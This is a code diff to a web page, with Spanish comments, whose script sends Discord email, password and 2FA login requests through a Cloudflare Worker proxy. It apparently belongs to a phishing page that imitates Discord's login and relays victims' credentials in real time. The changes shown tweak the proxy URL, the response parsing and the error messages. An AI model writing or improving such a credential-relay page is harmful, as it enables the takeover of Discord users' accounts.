@@ -51,9 +51,9 @@
 
   <script>
     // =====================================================================
-    // URL DE TU CLOUDFLARE WORKER (¡Asegúrate de que esté bien escrita!)
+    // TU URL DE CLOUDFLARE (Asegúrate de que NO tenga barra al final)
     // =====================================================================
-    const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev/';
+    const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
 
     let is2FAStep = false;
     let savedEmail = '';
@@ -68,7 +68,7 @@
     const title = document.getElementById('pageTitle');
     const subtitle = document.getElementById('pageSubtitle');
 
-    // Petición a Discord pasando por Cloudflare
+    // Petición a Discord a través de Cloudflare
     const callDiscord = async (endpoint, body) => {
       const target = `https://discord.com/api/v9${endpoint}`;
       const proxyUrl = `${CLOUDFLARE_WORKER}?url=${encodeURIComponent(target)}`;
@@ -84,7 +84,10 @@
           body: JSON.stringify(body)
         });
         clearTimeout(timeout);
-        return { ok: res.ok, status: res.status, data: await res.json() };
+        const text = await res.text();
+        let data;
+        try { data = JSON.parse(text); } catch(e) { throw new Error('Error de formato'); }
+        return { ok: res.ok, status: res.status, data };
       } catch (e) {
         clearTimeout(timeout);
         throw new Error('NETWORK_ERROR');
@@ -136,8 +139,7 @@
         } else if (status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          // Si hay error, muestra el mensaje exacto de Discord o un mensaje genérico
-          showError(data.message || 'Hubo un problema con Discord. Intenta de nuevo.');
+          showError('Hubo un problema con Discord. Intenta de nuevo.');
         }
       } catch (err) {
         showError('Red saturada. Intenta de nuevo.');
